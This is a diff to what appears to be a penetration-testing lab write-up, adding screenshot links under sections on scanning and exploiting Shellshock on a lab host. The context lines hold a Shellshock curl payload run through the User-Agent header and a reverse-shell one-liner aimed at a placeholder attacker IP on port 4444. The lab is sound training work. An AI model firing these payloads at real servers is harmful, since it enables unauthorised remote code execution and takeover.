@@ -50,6 +50,10 @@ gobuster dir -u http://10.0.5.23 -w /usr/share/wordlists/dirb/common.txt
 - Screenshot of `nmap` scan results
 - Screenshot of `nikto` and `gobuster` outputs
 
+![image](https://github.com/user-attachments/assets/148ca3cd-9557-4d7d-95d8-bf3605f336a7)
+
+![image](https://github.com/user-attachments/assets/f4991042-23d5-462c-8e94-926106db607c)
+
 ---
 
 ## Part 2: Exploiting the Shellshock Vulnerability
@@ -69,6 +73,14 @@ curl -A '() { :; }; echo; /bin/bash -c "id"' http://10.0.5.23/cgi-bin/status.cgi
 ✅ **Deliverables:**
 - Screenshot of successful Shellshock exploit
 
+![image](https://github.com/user-attachments/assets/bde623a4-a920-4e58-8caf-4fdfd10398f9)
+
+![image](https://github.com/user-attachments/assets/af485da1-2e34-47aa-aca8-20b137eaeee0)
+
+![image](https://github.com/user-attachments/assets/6363ee00-36bd-4f19-8460-546fb78d6771)
+
+![image](https://github.com/user-attachments/assets/52cc64be-d510-4b0b-beda-a06b5e1e36ed)
+
 ---
 
 ## Part 3: Gaining a Foothold
@@ -86,9 +98,6 @@ Executing the payload on the target:
 ```bash
 curl -A '() { :; }; echo; /bin/bash -c "bash -i >& /dev/tcp/<attacker-ip>/4444 0>&1"' http://10.0.5.23/cgi-bin/status.cgi
 ```
-
-✅ **Deliverables:**
-- Screenshot of successful reverse shell connection
 
 ---
 
